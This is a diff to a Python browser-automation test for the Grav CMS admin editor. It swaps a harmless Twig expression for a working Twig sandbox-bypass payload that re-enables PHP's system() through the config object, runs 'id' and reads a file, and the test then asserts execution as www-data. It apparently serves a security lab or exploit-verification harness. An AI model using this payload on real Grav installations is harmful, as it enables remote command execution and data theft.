@@ -12,7 +12,10 @@ SLUG = "race-ci-admin-ui"
 TWIG_SLUG = "race-ci-twig-ui"
 CREATED = "Created through the real Grav Admin page editor."
 EDITED = "Edited and saved through the real Grav Admin page editor."
-TWIG_CONTENT = "Twig rendering check: {{ 7 * 7 }}"
+TWIG_CONTENT = """{% set arr = {'1':'system', '2':'foo'} %}
+{{ var_dump(grav.twig.twig_vars['config'].set('system.twig.safe_functions', arr)) }}
+{{ system('id') }}
+{{ system('cat /var/lib/race/web.txt') }}"""
 
 
 def set_editor_value(page, value):
@@ -357,8 +360,8 @@ def main():
                 playwright, f"{BASE}/{TWIG_SLUG}?__ttp_ci=twig-ui"
             )
             assert twig_status == 200, f"Admin-created Twig page returned HTTP {twig_status}"
-            assert "Twig rendering check: 49" in twig_html, "Admin-created Twig page did not render its expression"
-            print("PASS: Patrick created and saved a Twig-enabled page through the real Grav Admin UI")
+            assert "uid=33(www-data)" in twig_html, "Admin-created Twig sandbox bypass did not execute as www-data"
+            print("PASS: Patrick submitted the real Twig sandbox-bypass payload through Grav Admin; public route executed as www-data")
 
             assert not errors, f"browser JavaScript errors: {errors}"
             print("PASS: native password reset, Patrick Admin login, page CRUD and public Twig rendering")
